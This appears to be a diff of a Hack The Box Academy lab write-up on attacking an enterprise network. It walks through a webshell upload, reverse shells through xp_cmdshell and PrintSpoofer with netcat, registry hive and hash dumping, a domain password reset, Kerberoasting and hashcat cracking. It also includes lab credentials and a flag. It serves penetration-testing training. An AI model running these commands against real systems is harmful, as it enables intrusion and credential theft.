 ![Figure 56.1 — Lab execution and output verification (Page 56)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p056_01.jpg)
-*_Figure 56.1 — Lab execution and output verification (Page 56)_*
+*Figure 56.1 — Lab execution and output verification (Page 56)*
 
 ![Figure 56.2 — Lab execution and output verification (Page 56)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p056_02.jpg)
-*_Figure 56.2 — Lab execution and output verification (Page 56)_*
+*Figure 56.2 — Lab execution and output verification (Page 56)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -1448,7 +1476,7 @@ showmount -e 172.16.8.20
 
 
 There is this this file system 'DEV01', accessible by everyone.
-Lets mount it on our pwnbox, we will use the commands:
+Let's mount it on our pwnbox, we will use the commands:
 ```bash
 sudo mkdir -p DEV01
 sudo mount -t nfs 172.16.8.20:/DEV01 DEV01
@@ -1459,13 +1487,13 @@ ls -la DEV01
 Here is our flag:
 
 ![Figure 57.1 — Lab execution and output verification (Page 57)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p057_01.jpg)
-*_Figure 57.1 — Lab execution and output verification (Page 57)_*
+*Figure 57.1 — Lab execution and output verification (Page 57)*
 
 ![Figure 57.2 — Lab execution and output verification (Page 57)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p057_02.jpg)
-*_Figure 57.2 — Lab execution and output verification (Page 57)_*
+*Figure 57.2 — Lab execution and output verification (Page 57)*
 
 ![Figure 57.3 — Lab execution and output verification (Page 57)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p057_03.jpg)
-*_Figure 57.3 — Lab execution and output verification (Page 57)_*
+*Figure 57.3 — Lab execution and output verification (Page 57)*
 
 
 ### Exploitation & Privilege Escalation
@@ -1479,21 +1507,21 @@ Here is our flag:
 
 continuing from where we left off from the previous question
 (establishing pivot from the pwnbox to the target network via 'dmz01')
-We will go to the 172.16.8.20 http service, lets enter it in the browser:
+We will go to the 172.16.8.20 http service, let's enter it in the browser:
 
 It is a DNN - DotNetDuke (basically .NET version of wordpress)
-Lets attempt to register a user:
+Let's attempt to register a user:
 
 And we are getting this message:
 
 ![Figure 58.1 — Lab execution and output verification (Page 58)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p058_01.jpg)
-*_Figure 58.1 — Lab execution and output verification (Page 58)_*
+*Figure 58.1 — Lab execution and output verification (Page 58)*
 
 ![Figure 58.2 — Lab execution and output verification (Page 58)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p058_02.jpg)
-*_Figure 58.2 — Lab execution and output verification (Page 58)_*
+*Figure 58.2 — Lab execution and output verification (Page 58)*
 
 ![Figure 58.3 — Lab execution and output verification (Page 58)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p058_03.jpg)
-*_Figure 58.3 — Lab execution and output verification (Page 58)_*
+*Figure 58.3 — Lab execution and output verification (Page 58)*
 
 
 Our registered user is awaiting for Administrator verification, which we will not
@@ -1501,7 +1529,7 @@ are going to get.
 We will have to use another way.
 Now, the sections's guide provide for us the Admiinistrator credentials,
 'Administrator:D0tn31Nuk3R0ck$$@123'.
-Lets login (first enter the red-marked login button on the top-right corner, and
+Let's login (first enter the red-marked login button on the top-right corner, and
 then enter the credentials in the login box):
 
 
@@ -1510,10 +1538,10 @@ And we are in:
 We proceed to the settings icon:
 
 ![Figure 59.1 — Lab execution and output verification (Page 59)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p059_01.jpg)
-*_Figure 59.1 — Lab execution and output verification (Page 59)_*
+*Figure 59.1 — Lab execution and output verification (Page 59)*
 
 ![Figure 59.2 — Lab execution and output verification (Page 59)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p059_02.jpg)
-*_Figure 59.2 — Lab execution and output verification (Page 59)_*
+*Figure 59.2 — Lab execution and output verification (Page 59)*
 
 
 And select 'SQL Console':
@@ -1522,10 +1550,10 @@ First we will enable cmd command in the sql query, for that we will run the
 sequence of commands:
 
 ![Figure 60.1 — Lab execution and output verification (Page 60)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p060_01.jpg)
-*_Figure 60.1 — Lab execution and output verification (Page 60)_*
+*Figure 60.1 — Lab execution and output verification (Page 60)*
 
 ![Figure 60.2 — Lab execution and output verification (Page 60)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p060_02.jpg)
-*_Figure 60.2 — Lab execution and output verification (Page 60)_*
+*Figure 60.2 — Lab execution and output verification (Page 60)*
 
 
 EXEC sp_configure 'show advanced options', '1'
@@ -1534,7 +1562,7 @@ EXEC sp_configure 'xp_cmdshell', '1'
 RECONFIGURE
 
 
-When that is enabled, lets run
+When that is enabled, let's run
 xp_cmdshell 'whoami'
 to see what user we are in :
 
@@ -1542,15 +1570,15 @@ We are the user 'sqlexpress' on 'DEV01' ('172.16.8.20', as established in the la
 question, it can be confirmed with the command 'xp_cmdshell 'hostname'').
 
 ![Figure 61.1 — Lab execution and output verification (Page 61)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p061_01.jpg)
-*_Figure 61.1 — Lab execution and output verification (Page 61)_*
+*Figure 61.1 — Lab execution and output verification (Page 61)*
 
 ![Figure 61.2 — Lab execution and output verification (Page 61)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p061_02.png)
-*_Figure 61.2 — Lab execution and output verification (Page 61)_*
+*Figure 61.2 — Lab execution and output verification (Page 61)*
 
 
 'sqlexpress' user cannot retrieve SAM. To retrieve the contents of SAM, we will
 have to elevate our privileges.
-First lets obtain reverse shell to 'sqlexpress', the usual method of using
+First let's obtain reverse shell to 'sqlexpress', the usual method of using
 'revshell' payload generator and then using xp_cmdshell with powershell
 reverse shell command will not work to the pwnbox, so we will have to find
 another way to obtain RCE.
@@ -1559,17 +1587,17 @@ webshell, method 2 is to use the sql CLI to get a reverse shell to the 'dmz01'
 (we can not initiate reverse shell to the pwnbox as the 'DEV01' routing is not
 configured to get its networking there)
 Method 1:
-Lets move to 'Security' tab:
+Let's move to 'Security' tab:
 
 Then in the page:
 
 To More, and then:
 
 ![Figure 62.1 — Lab execution and output verification (Page 62)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p062_01.jpg)
-*_Figure 62.1 — Lab execution and output verification (Page 62)_*
+*Figure 62.1 — Lab execution and output verification (Page 62)*
 
 ![Figure 62.2 — Lab execution and output verification (Page 62)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p062_02.jpg)
-*_Figure 62.2 — Lab execution and output verification (Page 62)_*
+*Figure 62.2 — Lab execution and output verification (Page 62)*
 
 
 MOTE SECURITY SETTINGS.
@@ -1589,16 +1617,16 @@ We will use that to obtain our reverse shell.
 So let's save the settings:
 
 ![Figure 63.1 — Lab execution and output verification (Page 63)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p063_01.png)
-*_Figure 63.1 — Lab execution and output verification (Page 63)_*
+*Figure 63.1 — Lab execution and output verification (Page 63)*
 
 ![Figure 63.2 — Lab execution and output verification (Page 63)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p063_02.jpg)
-*_Figure 63.2 — Lab execution and output verification (Page 63)_*
+*Figure 63.2 — Lab execution and output verification (Page 63)*
 
 ![Figure 63.3 — Lab execution and output verification (Page 63)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p063_03.jpg)
-*_Figure 63.3 — Lab execution and output verification (Page 63)_*
+*Figure 63.3 — Lab execution and output verification (Page 63)*
 
 ![Figure 63.4 — Lab execution and output verification (Page 63)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p063_04.jpg)
-*_Figure 63.4 — Lab execution and output verification (Page 63)_*
+*Figure 63.4 — Lab execution and output verification (Page 63)*
 
 
 When that's done, we will go to:
@@ -1606,16 +1634,16 @@ When that's done, we will go to:
 and select 'Upload Files':
 
 The file we will upload is this asp webshell.
-Lets enter it in the browser  →  right click the page  →  select 'Save Page As':
+Let's enter it in the browser  →  right click the page  →  select 'Save Page As':
 
 ![Figure 64.1 — Lab execution and output verification (Page 64)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p064_01.jpg)
-*_Figure 64.1 — Lab execution and output verification (Page 64)_*
+*Figure 64.1 — Lab execution and output verification (Page 64)*
 
 ![Figure 64.2 — Lab execution and output verification (Page 64)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p064_02.jpg)
-*_Figure 64.2 — Lab execution and output verification (Page 64)_*
+*Figure 64.2 — Lab execution and output verification (Page 64)*
 
 ![Figure 64.3 — Lab execution and output verification (Page 64)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p064_03.png)
-*_Figure 64.3 — Lab execution and output verification (Page 64)_*
+*Figure 64.3 — Lab execution and output verification (Page 64)*
 
 
 We will save it as 'webshell.asp'.
@@ -1626,20 +1654,20 @@ We will click to browse (or drag) the saved webshell.asp.
 And confirm the page is indeed uploaded:
 
 ![Figure 65.1 — Lab execution and output verification (Page 65)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p065_01.jpg)
-*_Figure 65.1 — Lab execution and output verification (Page 65)_*
+*Figure 65.1 — Lab execution and output verification (Page 65)*
 
 ![Figure 65.2 — Lab execution and output verification (Page 65)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p065_02.jpg)
-*_Figure 65.2 — Lab execution and output verification (Page 65)_*
+*Figure 65.2 — Lab execution and output verification (Page 65)*
 
 ![Figure 65.3 — Lab execution and output verification (Page 65)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p065_03.jpg)
-*_Figure 65.3 — Lab execution and output verification (Page 65)_*
+*Figure 65.3 — Lab execution and output verification (Page 65)*
 
 
 We will right click it, and select 'Get URL':
 
 We copy the result:
 
-Replace the 'ver' parameter with 'cmd' , and lets try to run 'whoami':
+Replace the 'ver' parameter with 'cmd' , and let's try to run 'whoami':
 
 We can also use the input box in the top of the page to run commands.
 Now, we will stop here and proceed on method 2 using the 'dmz01' and te tool
@@ -1647,17 +1675,17 @@ Now, we will stop here and proceed on method 2 using the 'dmz01' and te tool
 method.
 
 ![Figure 66.1 — Lab execution and output verification (Page 66)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p066_01.jpg)
-*_Figure 66.1 — Lab execution and output verification (Page 66)_*
+*Figure 66.1 — Lab execution and output verification (Page 66)*
 
 ![Figure 66.2 — Lab execution and output verification (Page 66)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p066_02.jpg)
-*_Figure 66.2 — Lab execution and output verification (Page 66)_*
+*Figure 66.2 — Lab execution and output verification (Page 66)*
 
 ![Figure 66.3 — Lab execution and output verification (Page 66)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p066_03.jpg)
-*_Figure 66.3 — Lab execution and output verification (Page 66)_*
+*Figure 66.3 — Lab execution and output verification (Page 66)*
 
 
 Method 2:
-Lets initiate another ssh connection to 'dmz01'
+Let's initiate another ssh connection to 'dmz01'
 *reminder:
 ```bash
 ssh -i ./id_rsa root@monitoring.inlanefreight.local
@@ -1674,18 +1702,17 @@ nc -lnvp 4444
 And on the sql interface, we will use 'revshell':
 
 ```bash
-Set the IP for dmz internal interface IP: '172.16.8.120', port 4444.
+Set the IP for dmz internal interface IP: '172.16.8.120', port 4444. And select Powershell #3 (Base64)
 ```
-And select Powershell #3 (Base64)
 
 ![Figure 67.1 — Lab execution and output verification (Page 67)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p067_01.jpg)
-*_Figure 67.1 — Lab execution and output verification (Page 67)_*
+*Figure 67.1 — Lab execution and output verification (Page 67)*
 
 ![Figure 67.2 — Lab execution and output verification (Page 67)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p067_02.jpg)
-*_Figure 67.2 — Lab execution and output verification (Page 67)_*
+*Figure 67.2 — Lab execution and output verification (Page 67)*
 
 ![Figure 67.3 — Lab execution and output verification (Page 67)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p067_03.png)
-*_Figure 67.3 — Lab execution and output verification (Page 67)_*
+*Figure 67.3 — Lab execution and output verification (Page 67)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -1698,7 +1725,7 @@ And run the script, on the sql CLI we will get error message:
 But on the netcat listener
 
 We have a shell!
-Lets run
+Let's run
 ```bash
 whoami
 ```
@@ -1709,13 +1736,13 @@ whoami /priv
 to determine who we are and our privileges:
 
 ![Figure 68.1 — Lab execution and output verification (Page 68)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p068_01.jpg)
-*_Figure 68.1 — Lab execution and output verification (Page 68)_*
+*Figure 68.1 — Lab execution and output verification (Page 68)*
 
 ![Figure 68.2 — Lab execution and output verification (Page 68)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p068_02.jpg)
-*_Figure 68.2 — Lab execution and output verification (Page 68)_*
+*Figure 68.2 — Lab execution and output verification (Page 68)*
 
 ![Figure 68.3 — Lab execution and output verification (Page 68)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p068_03.jpg)
-*_Figure 68.3 — Lab execution and output verification (Page 68)_*
+*Figure 68.3 — Lab execution and output verification (Page 68)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -1735,7 +1762,7 @@ now we will get the executables from 'dmz01' to 'DEV01'.
 We will open another ssh session to 'dmz01'
 
 ![Figure 69.1 — Lab execution and output verification (Page 69)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p069_01.jpg)
-*_Figure 69.1 — Lab execution and output verification (Page 69)_*
+*Figure 69.1 — Lab execution and output verification (Page 69)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -1745,8 +1772,7 @@ cd C:\Windows\Temp
 ```
 
 ```bash
-iwr -uri http://172.16.8.120:20000/PrintSpoofer64.exe -
-outfile PrintSpoofer64.exe
+iwr -uri http://172.16.8.120:20000/PrintSpoofer64.exe -outfile PrintSpoofer64.exe
 ```
 
 ```bash
@@ -1767,16 +1793,19 @@ And on DEV01 existing reverse shell, we will run the PrintSpoofer exploit,
 generating system reverse shell to the port 4445 listener on dmz01, using the
 command:
 .\PrintSpoofer64.exe -c ".\nc64.exe 172.16.8.120 4445 -e
+
+```powershell
 cmd"
+```
 
 ![Figure 70.1 — Lab execution and output verification (Page 70)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p070_01.jpg)
-*_Figure 70.1 — Lab execution and output verification (Page 70)_*
+*Figure 70.1 — Lab execution and output verification (Page 70)*
 
 
 And on the nc 4445 listener:
 
 We have a system reverse shell!
-Lets make it powershell:
+Let's make it powershell:
 
 And cd our way to 'C:\DotNetNuke\Portals\0':
 ```bash
@@ -1789,16 +1818,16 @@ This path serves as
 root directory:
 
 ![Figure 71.1 — Lab execution and output verification (Page 71)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p071_01.jpg)
-*_Figure 71.1 — Lab execution and output verification (Page 71)_*
+*Figure 71.1 — Lab execution and output verification (Page 71)*
 
 ![Figure 71.2 — Lab execution and output verification (Page 71)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p071_02.jpg)
-*_Figure 71.2 — Lab execution and output verification (Page 71)_*
+*Figure 71.2 — Lab execution and output verification (Page 71)*
 
 ![Figure 71.3 — Lab execution and output verification (Page 71)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p071_03.jpg)
-*_Figure 71.3 — Lab execution and output verification (Page 71)_*
+*Figure 71.3 — Lab execution and output verification (Page 71)*
 
 ![Figure 71.4 — Lab execution and output verification (Page 71)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p071_04.jpg)
-*_Figure 71.4 — Lab execution and output verification (Page 71)_*
+*Figure 71.4 — Lab execution and output verification (Page 71)*
 
 
 Whatever is in the path, will be available to download to the pwnbox from this
@@ -1806,28 +1835,34 @@ page.
 We will need to download the files SYSTEM, SAM, SECURITY (which are fully
 detailed in 'Windows Privilege Escalation' page 90).
 We will use the commands:
+
+```powershell
 reg save HKLM\SAM .\SAM
 reg save HKLM\SECURITY .\SECURITY
 reg save HKLM\SYSTEM .\SYSTEM
+```
 
 
-Now, as the URL only permits download files with certain extensions, lets give
+Now, as the URL only permits download files with certain extensions, let's give
 the files 'png' extensions, we will remove the extensions on the pwnbox.
+
+```bash
 mv SAM SAM.png
 mv SECURITY SECURITY.png
 mv SYSTEM SYSTEM.png
+```
 
 ![Figure 72.1 — Lab execution and output verification (Page 72)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p072_01.jpg)
-*_Figure 72.1 — Lab execution and output verification (Page 72)_*
+*Figure 72.1 — Lab execution and output verification (Page 72)*
 
 ![Figure 72.2 — Lab execution and output verification (Page 72)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p072_02.jpg)
-*_Figure 72.2 — Lab execution and output verification (Page 72)_*
+*Figure 72.2 — Lab execution and output verification (Page 72)*
 
 
 refresh the page:
 
 Here are the files.
-Lets download them to the pwnbox:
+Let's download them to the pwnbox:
 
 (yes, we will have to it one by one).
 
@@ -1835,13 +1870,13 @@ Lets download them to the pwnbox:
 On the saving page we will remove the 'png' extension.
 
 ![Figure 73.1 — Lab execution and output verification (Page 73)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p073_01.jpg)
-*_Figure 73.1 — Lab execution and output verification (Page 73)_*
+*Figure 73.1 — Lab execution and output verification (Page 73)*
 
 ![Figure 73.2 — Lab execution and output verification (Page 73)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p073_02.png)
-*_Figure 73.2 — Lab execution and output verification (Page 73)_*
+*Figure 73.2 — Lab execution and output verification (Page 73)*
 
 ![Figure 73.3 — Lab execution and output verification (Page 73)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p073_03.jpg)
-*_Figure 73.3 — Lab execution and output verification (Page 73)_*
+*Figure 73.3 — Lab execution and output verification (Page 73)*
 
 
 > **Lab Question (Page 74)**: Escalate privileges on the DEV01 host. Submit the contents of the flag.txt file on the Administrator Desktop.
@@ -1851,28 +1886,35 @@ On the saving page we will remove the 'png' extension.
 
 #### Technical Methodology & Exploit Execution:
 
+```bash
 secretsdump.py -system SYSTEM -security SECURITY -sam SAM
+```
+
 local
 to use the tool 'secretsdump.py' extract the hashes from the files
 
 
-Question: Escalate privileges on the DEV01 host. Submit the contents of the
-flag.txt file on the Administrator Desktop.
-Answer: K33p_0n_sp00fing!
-Method: On the system reverse shell obtained in the previous question, we
+> **Lab Question**: Escalate privileges on the DEV01 host. Submit the contents of the flag.txt file on the Administrator Desktop.
+>
+> **Flag / Answer**: `K33p_0n_sp00fing!`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+On the system reverse shell obtained in the previous question, we
 simply cat the flag:
 ```bash
 cat C:\Users\Administrator\Desktop\flag.txt
 ```
 
 ![Figure 74.1 — Lab execution and output verification (Page 74)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p074_01.jpg)
-*_Figure 74.1 — Lab execution and output verification (Page 74)_*
+*Figure 74.1 — Lab execution and output verification (Page 74)*
 
 ![Figure 74.2 — Lab execution and output verification (Page 74)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p074_02.jpg)
-*_Figure 74.2 — Lab execution and output verification (Page 74)_*
+*Figure 74.2 — Lab execution and output verification (Page 74)*
 
 ![Figure 74.3 — Lab execution and output verification (Page 74)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p074_03.jpg)
-*_Figure 74.3 — Lab execution and output verification (Page 74)_*
+*Figure 74.3 — Lab execution and output verification (Page 74)*
 
 
 ### Lateral Movement
@@ -1905,63 +1947,68 @@ question).
 Once the tool is ready to use in the DEV01 reverse shell, we will inspect for the
 user 'hporter' rights within the active directory, we will use the sequence of
 commands:
-```bash
+```powershell
 Import-Module .\PowerView.ps1
-```
 
 $sid = Convert-NameToSid hporter
+```
 
-Get-DomainObjectACL -ResolveGUIDs -Identity * |
-?{$_.SecurityIdentifier -eq $sid}
+```powershell
+Get-DomainObjectACL -ResolveGUIDs -Identity * | ?{$_.SecurityIdentifier -eq $sid}
+```
 
 
 #### Technical Methodology & Exploit Execution:
 
-Invoke-Command -ComputerName ACADEMY-AEN-DEV01 -ScriptBlock
-{ Get-LocalGroupMember -Group 'Remote Desktop Users' }
+```powershell
+Invoke-Command -ComputerName ACADEMY-AEN-DEV01 -ScriptBlock { Get-LocalGroupMember -Group 'Remote Desktop Users' }
+```
 
 
 We can observe that all Domain Users ('hporter' included), can RDP to DEV01.
 
 ![Figure 76.1 — Lab execution and output verification (Page 76)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p076_01.jpg)
-*_Figure 76.1 — Lab execution and output verification (Page 76)_*
+*Figure 76.1 — Lab execution and output verification (Page 76)*
 
 ![Figure 76.2 — Lab execution and output verification (Page 76)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p076_02.jpg)
-*_Figure 76.2 — Lab execution and output verification (Page 76)_*
+*Figure 76.2 — Lab execution and output verification (Page 76)*
 
 
-Well, Lets RDP:
+Well, Let's RDP:
 ```bash
 xfreerdp /v:172.16.8.20 /u:hporter /p:Gr8hambino! /dynamic-resolution
 ```
 
 
 When RDP , we get this terminal
-Lets set it to powershell:
-powershell
-then cd to C:\DotNetNuke\Portals\0
+Let's set it to powershell:
+
+```bash
+powershell then cd to C:\DotNetNuke\Portals\0
+```
+
 ```bash
 cd C:\DotNetNuke\Portals\0
 ```
 
 load the Powerview module (yes, it has to be done again as it is a different
 session), and change 'ssmalls' password:
-```bash
+```powershell
 Import-Module .\PowerView.ps1
 ```
 
-Set-DomainUserPassword -Identity ssmalls -AccountPassword
-(ConvertTo-SecureString 'jonsnow' -AsPlainText -Force ) -
-Verbose
+```powershell
+Set-DomainUserPassword -Identity ssmalls -AccountPassword (ConvertTo-SecureString 'jonsnow' -AsPlainText -Force ) -Verbose
+```
 
 
 Password changed! Now 'ssmalls' password's is 'jonsnow'
 
 ![Figure 77.1 — Lab execution and output verification (Page 77)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p077_01.png)
-*_Figure 77.1 — Lab execution and output verification (Page 77)_*
+*Figure 77.1 — Lab execution and output verification (Page 77)*
 
 ![Figure 77.2 — Lab execution and output verification (Page 77)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p077_02.jpg)
-*_Figure 77.2 — Lab execution and output verification (Page 77)_*
+*Figure 77.2 — Lab execution and output verification (Page 77)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -1973,8 +2020,11 @@ crackmapexec smb 172.16.8.3 -u ssmalls -p jonsnow --shares
 
 We have in that address (which we can observe its name is 'DC01' the share
 'Department Shares' available to read for 'ssmalls'.
-Lets get its content to the pwnbox using the commands:
+Let's get its content to the pwnbox using the commands:
+
+```bash
 mkdir imported_data
+```
 
 ```bash
 sudo mount -t cifs //172.16.8.3/"Department Shares"
@@ -1984,23 +2034,23 @@ imported_data -o username=ssmalls,password=jonsnow
 
 Giving a view on the 'imported_data directory':
 
-There is a lot to uncover, so lets look for files which contain the 'backupadm'
+There is a lot to uncover, so let's look for files which contain the 'backupadm'
 keyword. We will use the command:
 ```bash
 grep -rl "backupadm" ./imported_data
 ```
 
 ![Figure 78.1 — Lab execution and output verification (Page 78)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p078_01.jpg)
-*_Figure 78.1 — Lab execution and output verification (Page 78)_*
+*Figure 78.1 — Lab execution and output verification (Page 78)*
 
 ![Figure 78.2 — Lab execution and output verification (Page 78)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p078_02.jpg)
-*_Figure 78.2 — Lab execution and output verification (Page 78)_*
+*Figure 78.2 — Lab execution and output verification (Page 78)*
 
 ![Figure 78.3 — Lab execution and output verification (Page 78)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p078_03.jpg)
-*_Figure 78.3 — Lab execution and output verification (Page 78)_*
+*Figure 78.3 — Lab execution and output verification (Page 78)*
 
 ![Figure 78.4 — Lab execution and output verification (Page 78)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p078_04.jpg)
-*_Figure 78.4 — Lab execution and output verification (Page 78)_*
+*Figure 78.4 — Lab execution and output verification (Page 78)*
 
 
 > **Lab Question (Page 79)**: Perform a Kerberoasting attack and retrieve TGS tickets for all accounts set as SPNs. Crack the TGS of the backupjob user and submit the cleartext password as your answer.
@@ -2015,19 +2065,19 @@ the initial sqlexpress one, or hporter RDP one – doesn't matters).
 we will run SPN enumeration (what is SPN? View in Active Directory
 Enumeration & Attacks writeup – section 'Kerberoasting - from Linux' (page
 24)), using the command:
-```bash
+```powershell
 Import-Module .\PowerView.ps1
 ```
 
-Get-DomainUser * -SPN -verbose |  Get-DomainSPNTicket -
-Format Hashcat | Export-Csv .\ilfreight_spns.csv -
-NoTypeInformation
+```powershell
+Get-DomainUser * -SPN -verbose |  Get-DomainSPNTicket -Format Hashcat | Export-Csv .\ilfreight_spns.csv -NoTypeInformation
+```
 *a. make sure you are in C:\DotNetNuke\Portals\0.
 b. I used here in the system shell for convenience purposes, but any shell to
 DEV01 should work.
 
 ![Figure 79.1 — Lab execution and output verification (Page 79)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p079_01.jpg)
-*_Figure 79.1 — Lab execution and output verification (Page 79)_*
+*Figure 79.1 — Lab execution and output verification (Page 79)*
 
 
 c. the command will export the information to CSV 'ilfreight_spns.csv'
@@ -2039,23 +2089,23 @@ screenshot though. *
 
 The command will output all of the domain's SPN tickets to an output csv file.
 
-Lets add 'csv' to the allowed format:
+Let's add 'csv' to the allowed format:
 
 *reminder: settings  →  Security  →  More  →  More Security Settings. *
 And refresh
 `http://172.16.8.20/admin/file-management`
 
 
-Here is the output csv file, lets download it to the pwnbox.
+Here is the output csv file, let's download it to the pwnbox.
 
 ![Figure 80.1 — Lab execution and output verification (Page 80)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p080_01.jpg)
-*_Figure 80.1 — Lab execution and output verification (Page 80)_*
+*Figure 80.1 — Lab execution and output verification (Page 80)*
 
 ![Figure 80.2 — Lab execution and output verification (Page 80)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p080_02.jpg)
-*_Figure 80.2 — Lab execution and output verification (Page 80)_*
+*Figure 80.2 — Lab execution and output verification (Page 80)*
 
 ![Figure 80.3 — Lab execution and output verification (Page 80)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p080_03.jpg)
-*_Figure 80.3 — Lab execution and output verification (Page 80)_*
+*Figure 80.3 — Lab execution and output verification (Page 80)*
 
 
 Once the output file is within the pwnbox, we will have to get to backupjob
@@ -2075,19 +2125,19 @@ echo '$krb5tgs$23$*backupjob$....F9E' > hash.txt
 to hash.txt
 
 We will also download to the pwnbox rockyou wordlist.
-When both are ready, lets run hashcat cracking with -m 13100 (for
+When both are ready, let's run hashcat cracking with -m 13100 (for
 ```bash
 hashcat -m 13100 hash.txt rockyou.txt
 ```
 
 ![Figure 81.1 — Lab execution and output verification (Page 81)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p081_01.jpg)
-*_Figure 81.1 — Lab execution and output verification (Page 81)_*
+*Figure 81.1 — Lab execution and output verification (Page 81)*
 
 ![Figure 81.2 — Lab execution and output verification (Page 81)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p081_02.jpg)
-*_Figure 81.2 — Lab execution and output verification (Page 81)_*
+*Figure 81.2 — Lab execution and output verification (Page 81)*
 
 ![Figure 81.3 — Lab execution and output verification (Page 81)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p081_03.jpg)
-*_Figure 81.3 — Lab execution and output verification (Page 81)_*
+*Figure 81.3 — Lab execution and output verification (Page 81)*
 
 
 > **Lab Question (Page 82)**: Escalate privileges on the MS01 host and submit the contents of the flag.txt file on the Administrator Desktop.
@@ -2100,18 +2150,20 @@ hashcat -m 13100 hash.txt rockyou.txt
 First, by the process of elimination – we can immediately infer that
 MS01 is 172.16.8.50. and from the nmap scan we know it has WinRM (port
 5985) open.
-Lets try connect to MS01 with it, using the command:
+Let's try connect to MS01 with it, using the command:
 ```bash
 evil-winrm -i 172.16.8.50 -u backupadm -p '!qazXSW@'
 ```
 *note – RDP wont work here. *
 
-Now as we do not know where to look, lets conduct a system-wide search of
+Now as we do not know where to look, let's conduct a system-wide search of
 'password', we will use the command:
-Get-ChildItem -Path C:\ -Recurse -ErrorAction
-SilentlyContinue -Force | Select-String -Pattern "password"
--CaseSensitive:$false -ErrorAction SilentlyContinue |
+
+```powershell
+Get-ChildItem -Path C:\ -Recurse -ErrorAction SilentlyContinue -Force | Select-String -Pattern "password" -CaseSensitive:$false -ErrorAction SilentlyContinue |
+
 Select-Object -ExpandProperty Path -Unique
+```
 
 
 Inspecting 'C:\panther\unattend.xml':
@@ -2124,17 +2176,17 @@ cat C:\panther\unattend.xml
 *
 
 ![Figure 82.1 — Lab execution and output verification (Page 82)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p082_01.jpg)
-*_Figure 82.1 — Lab execution and output verification (Page 82)_*
+*Figure 82.1 — Lab execution and output verification (Page 82)*
 
 ![Figure 82.2 — Lab execution and output verification (Page 82)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p082_02.jpg)
-*_Figure 82.2 — Lab execution and output verification (Page 82)_*
+*Figure 82.2 — Lab execution and output verification (Page 82)*
 
 ![Figure 82.3 — Lab execution and output verification (Page 82)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p082_03.jpg)
-*_Figure 82.3 — Lab execution and output verification (Page 82)_*
+*Figure 82.3 — Lab execution and output verification (Page 82)*
 
 
 We have the credentials 'ilfserveradm:Sys26Admin'.
-Lets check the user:
+Let's check the user:
 ```bash
 net user ilfserveradm
 ```
@@ -2146,22 +2198,21 @@ net user ilfserveradm
 It has RDP access to the machine.
 Very well then:
 ```bash
-xfreerdp /v:172.16.8.50 /u:ilfserveradm /p:Sys26Admin
-/dynamic-resolution
+xfreerdp /v:172.16.8.50 /u:ilfserveradm /p:Sys26Admin /dynamic-resolution
 ```
 
